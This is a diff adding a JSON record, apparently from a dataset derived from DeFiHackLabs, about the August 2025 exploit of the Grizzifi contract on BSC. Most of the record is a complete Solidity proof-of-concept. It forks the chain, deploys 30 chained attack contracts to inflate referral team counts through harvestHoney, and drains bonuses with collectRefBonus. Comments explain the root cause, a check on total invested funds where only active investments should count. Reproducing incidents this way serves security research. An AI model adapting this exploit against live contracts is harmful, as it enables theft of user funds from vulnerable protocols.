@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250801_grizzifi",
+  "slug": "grizzifi_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Grizzifi",
+  "attack_date": "2025-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x21ab8943380b752306abf4d49c203b011a89266b#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 61k USD\n// Attacker : https://bscscan.com/address/0xe2336b08a43f87a4ac8de7707ab7333ba4dbaf7c\n// Attack Contract : https://bscscan.com/address/0xEd35746F389177eCD52A16987b2aaC74AA0c1128\n// Vulnerable Contract : https://bscscan.com/address/0x21ab8943380b752306abf4d49c203b011a89266b\n// Attack Tx : https://bscscan.com/tx/0x36438165d701c883fd9a03631ee0cdeec35a138153720006ab59264db7e075c1\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x21ab8943380b752306abf4d49c203b011a89266b#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/MetaTrustAlert/status/1955967862276829375\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant GRIZZIFI = 0x21ab8943380B752306aBF4D49C203B011A89266B;\naddress constant BSC_USD = 0x55d398326f99059fF775485246999027B3197955;\n\ncontract Grizzifi is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 57478534 - 1;\n    address[] public attackContracts = new address[](30);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        deal(BSC_USD, address(this), 600 ether);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = BSC_USD;\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n\n        // Step 1: create 30 attack contracts and send 20 bsc-usd to each attack contract\n        // https://bscscan.com/tx/0x4302de51c8126e7934da9be1affbde73e5153fe1f9d0200a738a269fe07d22c7\n        for (uint256 i = 0; i < 30; i++) {\n            AttackContract1 ac1 = new AttackContract1();\n            attackContracts[i] = address(ac1);\n            IERC20(BSC_USD).transfer(address(ac1), 20 ether);\n        }\n\n        // Step 2: run grizzifi.harvestHoney\n        // https://bscscan.com/tx/0x36438165d701c883fd9a03631ee0cdeec35a138153720006ab59264db7e075c1\n\n        // The root cause is, in the _incrementUplineTeamCount(), \n        // it checks the `totalInvested` (including withdrawn) instead of active investments\n        address regCenter = address(0);\n        for (uint256 i = 0; i < 30; i++) {\n            address ac1 = attackContracts[i];\n            AttackContract1(ac1).init(GRIZZIFI, regCenter);\n            regCenter = ac1;\n        }\n\n        // Step 3: withdraw\n        // 0xdb5296b19693c3c5032abe5c385a4f0cd14e863f3d44f018c1ed318fa20058f7\n        for (uint256 i = 0; i < 30; i++) {\n            // ignore the Grizzifi: No referral or milestone bonuses to claim error\n            try AttackContract1(attackContracts[i]).withdraw(GRIZZIFI) {\n            } catch {\n            }\n        }\n    }\n}\n\n\ncontract AttackContract1 {\n    function init(address owner, address regCenter) public {\n        IERC20 bscUsd = IERC20(BSC_USD);\n        IGrizzifi grizzifi = IGrizzifi(owner);\n\n        bscUsd.approve(owner, type(uint256).max);\n        grizzifi.harvestHoney(0, 10 ether, regCenter);\n\n        AttackContract2 ac2 = new AttackContract2();\n        bscUsd.transfer(address(ac2), 10 ether);\n        ac2.run(BSC_USD, owner, regCenter);\n    }\n    function withdraw(address token) public {\n        IGrizzifi(token).collectRefBonus();\n        IERC20 bscUsd = IERC20(BSC_USD);\n        bscUsd.transfer(msg.sender, bscUsd.balanceOf(address(this)));\n    }\n}\n\ncontract AttackContract2 {\n    function run(address token, address router0, address router1) public {\n        IERC20(token).approve(router0, type(uint256).max);\n        IGrizzifi(router0).harvestHoney(0, 10 ether, router1);\n    }\n}\n\ninterface IGrizzifi {\n    function harvestHoney(uint256 _planId, uint256 _amount, address _referrer) external;\n    function collectRefBonus() external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-08/Grizzifi_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/MetaTrustAlert/status/1955967862276829375"
+    ]
+  }
+}
